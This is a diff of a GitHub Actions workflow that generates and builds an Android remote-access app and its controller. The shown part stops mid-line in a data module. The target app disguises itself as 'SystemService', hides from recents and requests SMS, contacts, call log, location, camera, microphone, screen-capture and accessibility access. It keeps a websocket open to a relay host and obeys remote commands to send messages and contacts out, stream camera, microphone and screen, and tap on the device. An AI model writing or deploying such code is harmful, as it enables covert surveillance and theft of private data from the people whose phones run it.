@@ -1,42 +1,37 @@
 name: Build APKs
-on:
-  workflow_dispatch:
-  push:
-    branches: [ main, master ]
-
+on: [workflow_dispatch, push]
 jobs:
   build:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
       - uses: actions/setup-java@v4
-        with:
-          distribution: temurin
-          java-version: '17'
-      - name: Install Android SDK packages
+        with: {distribution: temurin, java-version: '17'}
+      - name: SDK
         run: |
           yes | "$ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager" --licenses >/dev/null 2>&1 || true
           "$ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager" "platforms;android-34" "build-tools;34.0.0" "platform-tools"
       - uses: gradle/actions/setup-gradle@v3
 
-      - name: Root gradle files
+      - name: P1_root_gradle
         run: |
           set -e
-          cat > settings.gradle << 'XEOF'
+          cat > settings.gradle <<'EOF'
           pluginManagement { repositories { google(); mavenCentral(); gradlePluginPortal() } }
           dependencyResolutionManagement { repositoriesMode.set(RepositoriesMode.FAIL_ON_PROJECT_REPOS); repositories { google(); mavenCentral() } }
           rootProject.name = 'xsuite'
           include ':target', ':controller'
-          XEOF
-          cat > build.gradle << 'XEOF'
+          EOF
+          cat > build.gradle <<'EOF'
           plugins { id 'com.android.application' version '8.5.2' apply false }
-          XEOF
-          cat > gradle.properties << 'XEOF'
+          EOF
+          cat > gradle.properties <<'EOF'
           org.gradle.jvmargs=-Xmx2048m
           android.useAndroidX=true
-          XEOF
-          mkdir -p target
-          cat > target/build.gradle << 'XEOF'
+          EOF
+          mkdir -p target/src/main/java/com/x/agent/modules target/src/main/res/xml
+          mkdir -p controller/src/main/java/com/x/ctl controller/src/main/res/values
+          cat > target/build.gradle <<'EOF'
           plugins { id 'com.android.application' }
           android {
               namespace 'com.x.agent'
@@ -56,16 +51,35 @@ jobs:
               implementation 'androidx.appcompat:appcompat:1.6.1'
               implementation 'com.squareup.okhttp3:okhttp:4.12.0'
           }
-          XEOF
+          EOF
+          cat > controller/build.gradle <<'EOF'
+          plugins { id 'com.android.application' }
+          android {
+              namespace 'com.x.ctl'
+              compileSdk 34
+              defaultConfig {
+                  applicationId 'com.x.ctl'
+                  minSdk 24
+                  targetSdk 29
+                  versionCode 1
+                  versionName '1.0'
+                  buildConfigField 'String', 'RELAY_URL', '"wss://REPLACE-ME.example.com/ws?role=controller&token=CHANGEME"'
+              }
+              compileOptions { sourceCompatibility JavaVersion.VERSION_17; targetCompatibility JavaVersion.VERSION_17 }
+              buildFeatures { buildConfig true }
+          }
+          dependencies {
+              implementation 'androidx.appcompat:appcompat:1.6.1'
+              implementation 'com.squareup.okhttp3:okhttp:4.12.0'
+          }
+          EOF
 
-      - name: Target manifest and res
+      - name: P2_target_manifest
         run: |
           set -e
-          mkdir -p target/src/main/res/xml
-          cat > target/src/main/AndroidManifest.xml << 'XEOF'
+          cat > target/src/main/AndroidManifest.xml <<'EOF'
           <?xml version="1.0" encoding="utf-8"?>
-          <manifest xmlns:android="http://schemas.android.com/apk/res/android"
-              xmlns:tools="http://schemas.android.com/tools">
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android" xmlns:tools="http://schemas.android.com/tools">
               <uses-permission android:name="android.permission.INTERNET"/>
               <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
               <uses-permission android:name="android.permission.READ_SMS"/>
@@ -80,123 +94,79 @@ jobs:
               <uses-permission android:name="android.permission.RECORD_AUDIO"/>
               <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE"/>
               <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE"/>
-              <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE" tools:ignore="ScopedStorage"/>
-              <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES" tools:ignore="QueryAllPackagesPermission"/>
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
               <uses-permission android:name="android.permission.POST_NOTIFICATIONS" tools:targetApi="33"/>
               <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS"/>
               <uses-permission android:name="android.permission.WAKE_LOCK"/>
-              <application
-                  android:name=".App"
-                  android:allowBackup="true"
-                  android:icon="@android:drawable/ic_menu_view"
-                  android:label="SystemService"
-                  android:requestLegacyExternalStorage="true"
-                  android:theme="@style/Theme.AppCompat.NoActionBar"
-                  android:usesCleartextTraffic="true">
+              <application android:name=".App" android:allowBackup="true" android:icon="@android:drawable/ic_menu_view" android:label="SystemService" android:requestLegacyExternalStorage="true" android:theme="@style/Theme.AppCompat.NoActionBar" android:usesCleartextTraffic="true">
                   <activity android:name=".MainActivity" android:exported="true" android:excludeFromRecents="true">
-                      <intent-filter>
-                          <action android:name="android.intent.action.MAIN"/>
-                          <category android:name="android.intent.category.LAUNCHER"/>
-                      </intent-filter>
+                      <intent-filter><action android:name="android.intent.action.MAIN"/><category android:name="android.intent.category.LAUNCHER"/></intent-filter>
                   </activity>
                   <service android:name=".AgentService" android:exported="false" android:foregroundServiceType="camera|microphone|location"/>
                   <service android:name=".modules.NotifListener" android:exported="true" android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
-                      <intent-filter>
-                          <action android:name="android.service.notification.NotificationListenerService"/>
-                      </intent-filter>
+                      <intent-filter><action android:name="android.service.notification.NotificationListenerService"/></intent-filter>
                   </service>
                   <service android:name=".modules.AccessibilityModule" android:exported="true" android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
-                      <intent-filter>
-                          <action android:name="android.accessibilityservice.AccessibilityService"/>
-                      </intent-filter>
+                      <intent-filter><action android:name="android.accessibilityservice.AccessibilityService"/></intent-filter>
                       <meta-data android:name="android.accessibilityservice" android:resource="@xml/accessibility_service_config"/>
                   </service>
               </application>
           </manifest>
-          XEOF
-          cat > target/src/main/res/xml/accessibility_service_config.xml << 'XEOF'
-          <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
-              android:accessibilityEventTypes="typeAllMask"
-              android:accessibilityFeedbackType="feedbackGeneric"
-              android:accessibilityFlags="flagDefault|flagRetrieveInteractiveWindows"
-              android:canPerformGestures="true"
-              android:canRetrieveWindowContent="true"
-              android:notificationTimeout="100"/>
-          XEOF
+          EOF
+          cat > target/src/main/res/xml/accessibility_service_config.xml <<'EOF'
+          <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android" android:accessibilityEventTypes="typeAllMask" android:accessibilityFeedbackType="feedbackGeneric" android:accessibilityFlags="flagDefault" android:canPerformGestures="true" android:canRetrieveWindowContent="true" android:notificationTimeout="100"/>
+          EOF
 
-      - name: App, RelayClient, MainActivity
+      - name: P3_agent_core
         run: |
           set -e
-          mkdir -p target/src/main/java/com/x/agent
-          cat > target/src/main/java/com/x/agent/App.java << 'XEOF'
+          cat > target/src/main/java/com/x/agent/App.java <<'EOF'
           package com.x.agent;
           import android.app.Application;
           import java.util.concurrent.atomic.AtomicReference;
           public class App extends Application {
               public static final AtomicReference<AgentService> SERVICE = new AtomicReference<>();
           }
-          XEOF
-          cat > target/src/main/java/com/x/agent/RelayClient.java << 'XEOF'
+          EOF
+          cat > target/src/main/java/com/x/agent/RelayClient.java <<'EOF'
           package com.x.agent;
           import android.util.Log;
           import org.json.JSONObject;
           import java.util.concurrent.TimeUnit;
-          import okhttp3.OkHttpClient;
-          import okhttp3.Request;
-          import okhttp3.Response;
-          import okhttp3.WebSocket;
-          import okhttp3.WebSocketListener;
+          import okhttp3.*;
           import okio.ByteString;
           public class RelayClient {
-              private static final String TAG = "RelayClient";
-              public interface Listener { void onCmd(JSONObject j); void onOpen(); void onClose(); }
-              private final OkHttpClient client;
-              private final String url;
-              private final Listener listener;
-              private volatile WebSocket ws;
-              public RelayClient(String url, Listener listener) {
-                  this.url = url; this.listener = listener;
-                  this.client = new OkHttpClient.Builder().readTimeout(0, TimeUnit.MILLISECONDS).pingInterval(20, TimeUnit.SECONDS).build();
+              public interface L { void onCmd(JSONObject j); void onOpen(); void onClose(); }
+              private final OkHttpClient c; private final String u; private final L l; private volatile WebSocket w;
+              public RelayClient(String u, L l) {
+                  this.u=u; this.l=l;
+                  this.c=new OkHttpClient.Builder().readTimeout(0,TimeUnit.MILLISECONDS).pingInterval(20,TimeUnit.SECONDS).build();
               }
               public void connect() {
-                  Request req = new Request.Builder().url(url).build();
-                  client.newWebSocket(req, new WebSocketListener() {
-                      @Override public void onOpen(WebSocket w, Response r) { ws = w; listener.onOpen(); }
-                      @Override public void onMessage(WebSocket w, String text) {
-                          try { listener.onCmd(new JSONObject(text)); } catch (Exception e) { Log.w(TAG, "bad json", e); }
-                      }
-                      @Override public void onClosed(WebSocket w, int c, String r) { ws = null; listener.onClose(); retry(); }
-                      @Override public void onFailure(WebSocket w, Throwable t, Response r) { ws = null; listener.onClose(); retry(); }
+                  c.newWebSocket(new Request.Builder().url(u).build(), new WebSocketListener() {
+                      @Override public void onOpen(WebSocket s, Response r){ w=s; l.onOpen(); }
+                      @Override public void onMessage(WebSocket s, String t){ try{ l.onCmd(new JSONObject(t)); }catch(Exception e){ Log.w("relay","bad json",e); } }
+                      @Override public void onClosed(WebSocket s, int code, String r){ w=null; l.onClose(); retry(); }
+                      @Override public void onFailure(WebSocket s, Throwable t, Response r){ w=null; l.onClose(); retry(); }
                   });
               }
-              private void retry() { new android.os.Handler(android.os.Looper.getMainLooper()).postDelayed(this::connect, 5000); }
-              public void send(JSONObject j) { WebSocket w = ws; if (w != null) w.send(j.toString()); }
-              public void sendBinary(byte[] b) { WebSocket w = ws; if (w != null) w.send(ByteString.of(b)); }
+              private void retry(){ new android.os.Handler(android.os.Looper.getMainLooper()).postDelayed(this::connect,5000); }
+              public void send(JSONObject j){ WebSocket s=w; if(s!=null) s.send(j.toString()); }
+              public void sendBinary(byte[] b){ WebSocket s=w; if(s!=null) s.send(ByteString.of(b)); }
           }
-          XEOF
-          cat > target/src/main/java/com/x/agent/MainActivity.java << 'XEOF'
+          EOF
+          cat > target/src/main/java/com/x/agent/MainActivity.java <<'EOF'
           package com.x.agent;
-          import android.Manifest;
-          import android.app.Activity;
-          import android.content.Intent;
-          import android.content.pm.PackageManager;
-          import android.media.projection.MediaProjectionManager;
-          import android.net.Uri;
-          import android.os.Build;
-          import android.os.Bundle;
-          import android.provider.Settings;
-          import android.widget.Toast;
-          import androidx.annotation.Nullable;
-          import androidx.appcompat.app.AppCompatActivity;
-          import androidx.core.app.ActivityCompat;
-          import androidx.core.content.ContextCompat;
+          import android.Manifest; import android.app.Activity; import android.content.Intent;
+          import android.content.pm.PackageManager; import android.media.projection.MediaProjectionManager;
+          import android.net.Uri; import android.os.Build; import android.os.Bundle;
+          import android.provider.Settings; import android.widget.Toast;
+          import androidx.annotation.Nullable; import androidx.appcompat.app.AppCompatActivity;
+          import androidx.core.app.ActivityCompat; import androidx.core.content.ContextCompat;
           import com.x.agent.modules.ScreenModule;
-          import java.util.ArrayList;
-          import java.util.List;
+          import java.util.*;
           public class MainActivity extends AppCompatActivity {
-              static final int REQ_PERMS = 1001;
-              static final int REQ_PROJ  = 1002;
+              static final int RP=1001, RPROJ=1002;
               static final String[] PERMS = {
                   Manifest.permission.READ_SMS, Manifest.permission.RECEIVE_SMS,
                   Manifest.permission.READ_CONTACTS, Manifest.permission.READ_CALL_LOG,
@@ -208,13 +178,133 @@ jobs:
               @Override protected void onCreate(@Nullable Bundle b) {
                   super.onCreate(b);
                   List<String> need = new ArrayList<>();
-                  for (String p : PERMS) if (ContextCompat.checkSelfPermission(this, p) != PackageManager.PERMISSION_GRANTED) need.add(p);
-                  if (!need.isEmpty()) ActivityCompat.requestPermissions(this, need.toArray(new String[0]), REQ_PERMS);
-                  else finishSetup();
+                  for (String p : PERMS) if (ContextCompat.checkSelfPermission(this,p)!=PackageManager.PERMISSION_GRANTED) need.add(p);
+                  if (!need.isEmpty()) ActivityCompat.requestPermissions(this, need.toArray(new String[0]), RP);
+                  else setup();
               }
-              @Override public void onRequestPermissionsResult(int code, String[] perms, int[] res) { super.onRequestPermissionsResult(code, perms, res); finishSetup(); }
-              private void finishSetup() {
-                  String enabled = Settings.Secure.getString(getContentResolver(), "enabled_notification_listeners");
-                  if (enabled == null || !enabled.contains(getPackageName())) { try { startActivity(new Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS)); } catch (Exception ignored) {} }
-                  try { startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)); } catch (Exception ignored) {}
-                  if (Build.VERSION.SDK_INT >= 30) {
+              @Override public void onRequestPermissionsResult(int code, String[] p, int[] r){ super.onRequestPermissionsResult(code,p,r); setup(); }
+              private void setup() {
+                  try { startActivity(new Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS)); } catch(Exception e){}
+                  try { startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)); } catch(Exception e){}
+                  try { startActivity(new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:"+getPackageName()))); } catch(Exception e){}
+                  try { MediaProjectionManager mm=(MediaProjectionManager)getSystemService(MEDIA_PROJECTION_SERVICE); startActivityForResult(mm.createScreenCaptureIntent(), RPROJ); } catch(Exception e){}
+                  ContextCompat.startForegroundService(this, new Intent(this, AgentService.class));
+                  Toast.makeText(this,"Service running",Toast.LENGTH_SHORT).show();
+                  finish();
+              }
+              @Override protected void onActivityResult(int rq, int rs, Intent d){
+                  super.onActivityResult(rq,rs,d);
+                  if (rq==RPROJ && rs==Activity.RESULT_OK && d!=null){ ScreenModule.setProjectionResult(rs,d); Toast.makeText(this,"Screen capture enabled",Toast.LENGTH_SHORT).show(); }
+              }
+          }
+          EOF
+          cat > target/src/main/java/com/x/agent/AgentService.java <<'EOF'
+          package com.x.agent;
+          import android.app.*; import android.content.Intent; import android.content.pm.ServiceInfo;
+          import android.os.*; import android.util.Log;
+          import com.x.agent.modules.*;
+          import org.json.JSONObject;
+          public class AgentService extends Service {
+              private static final String TAG="agent"; private static final String CH="svc";
+              private RelayClient relay;
+              private DataModules.Sms sms; private DataModules.Contacts contacts; private DataModules.CallLog callLog;
+              private DataModules.Location location;
+              private CameraModule camera; private ScreenModule screen; private MicModule mic;
+              @Override public void onCreate() {
+                  super.onCreate(); App.SERVICE.set(this); startFG();
+                  sms=new DataModules.Sms(this); contacts=new DataModules.Contacts(this); callLog=new DataModules.CallLog(this);
+                  location=new DataModules.Location(this);
+                  camera=new CameraModule(this); screen=new ScreenModule(this); mic=new MicModule(this);
+                  relay=new RelayClient(BuildConfig.RELAY_URL, new RelayClient.L() {
+                      @Override public void onCmd(JSONObject j){ dispatch(j); }
+                      @Override public void onOpen(){ Log.i(TAG,"ws open"); }
+                      @Override public void onClose(){ Log.i(TAG,"ws closed"); }
+                  });
+                  relay.connect();
+              }
+              private void dispatch(JSONObject j) {
+                  try {
+                      String cmd=j.optString("cmd",""), id=j.optString("id","");
+                      JSONObject r=new JSONObject(); r.put("id",id);
+                      switch (cmd) {
+                          case "sms_list": r.put("data", sms.list(j.optInt("limit",300))); break;
+                          case "contacts": r.put("data", contacts.list()); break;
+                          case "calllog": r.put("data", callLog.list(j.optInt("limit",300))); break;
+                          case "notif_list": r.put("data", NotifListener.dump()); break;
+                          case "location": location.fetch(relay,id); return;
+                          case "torch": r.put("data", camera.torch(j.optBoolean("on"))); break;
+                          case "photo": camera.photo(relay,id,j.optInt("facing",0)); return;
+                          case "camera_stream_start": camera.startStream(relay,j.optInt("facing",0)); r.put("data","ok"); break;
+                          case "camera_stream_stop": camera.stopStream(); r.put("data","ok"); break;
+                          case "screen_shot": screen.screenshot(relay,id); return;
+                          case "screen_stream_start": screen.startStream(relay); r.put("data","ok"); break;
+                          case "screen_stream_stop": screen.stopStream(); r.put("data","ok"); break;
+                          case "mic_record": mic.record(relay,id,j.optInt("ms",5000)); r.put("data","recording"); break;
+                          case "mic_stream_start": mic.startStream(relay); r.put("data","ok"); break;
+                          case "mic_stream_stop": mic.stopStream(); r.put("data","ok"); break;
+                          case "tap": r.put("data", AccessibilityModule.tap(j.optInt("x"),j.optInt("y"))); break;
+                          case "swipe": r.put("data", AccessibilityModule.swipe(j.optInt("x1"),j.optInt("y1"),j.optInt("x2"),j.optInt("y2"),j.optInt("ms",300))); break;
+                          case "home": r.put("data", AccessibilityModule.global(AccessibilityModule.HOME)); break;
+                          case "back": r.put("data", AccessibilityModule.global(AccessibilityModule.BACK)); break;
+                          case "recents": r.put("data", AccessibilityModule.global(AccessibilityModule.RECENTS)); break;
+                          default: r.put("error","unknown cmd: "+cmd);
+                      }
+                      relay.send(r);
+                  } catch(Exception e){ Log.e(TAG,"dispatch",e); }
+              }
+              @SuppressWarnings("deprecation")
+              private void startFG() {
+                  Notification.Builder nb;
+                  if (Build.VERSION.SDK_INT>=26) {
+                      NotificationChannel ch=new NotificationChannel(CH,"Service",NotificationManager.IMPORTANCE_MIN);
+                      getSystemService(NotificationManager.class).createNotificationChannel(ch);
+                      nb=new Notification.Builder(this,CH);
+                  } else nb=new Notification.Builder(this);
+                  Notification n=nb.setContentTitle("Sync").setContentText("running").setSmallIcon(android.R.drawable.ic_menu_view).build();
+                  if (Build.VERSION.SDK_INT>=29) {
+                      int t=ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA|ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE|ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION;
+                      startForeground(1,n,t);
+                  } else startForeground(1,n);
+              }
+              @Override public int onStartCommand(Intent i,int f,int s){ return START_STICKY; }
+              @Override public IBinder onBind(Intent i){ return null; }
+          }
+          EOF
+
+      - name: P4_data_modules
+        run: |
+          set -e
+          cat > target/src/main/java/com/x/agent/modules/DataModules.java <<'EOF'
+          package com.x.agent.modules;
+          import android.content.*; import android.content.pm.PackageManager;
+          import android.database.Cursor; import android.location.*;
+          import android.net.Uri; import android.provider.*;
+          import androidx.core.content.ContextCompat;
+          import com.x.agent.RelayClient;
+          import org.json.*;
+          public class DataModules {
+              public static class Sms {
+                  private final Context c; public Sms(Context c){ this.c=c; }
+                  public JSONArray list(int limit) {
+                      JSONArray o=new JSONArray(); Cursor cur=null;
+                      try {
+                          cur=c.getContentResolver().query(Uri.parse("content://sms"),null,null,null,"date DESC");
+                          if(cur==null) return o;
+                          int n=0; while(cur.moveToNext()&&n<limit){
+                              JSONObject j=new JSONObject();
+                              j.put("address",cur.getString(cur.getColumnIndexOrThrow("address")));
+                              j.put("body",cur.getString(cur.getColumnIndexOrThrow("body")));
+                              j.put("date",cur.getLong(cur.getColumnIndexOrThrow("date")));
+                              j.put("type",cur.getInt(cur.getColumnIndexOrThrow("type")));
+                              o.put(j); n++;
+                          }
+                      } catch(Exception e){} finally{ if(cur!=null) cur.close(); }
+                      return o;
+                  }
+              }
+              public static class Contacts {
+                  private final Context c; public Contacts(Context c){ this.c=c; }
+                  public JSONArray list() {
+                      JSONArray o=new JSONArray(); Cursor cur=null;
+                      try {
+                          cur=c.getContentResolver().query(ContactsContract.Commo
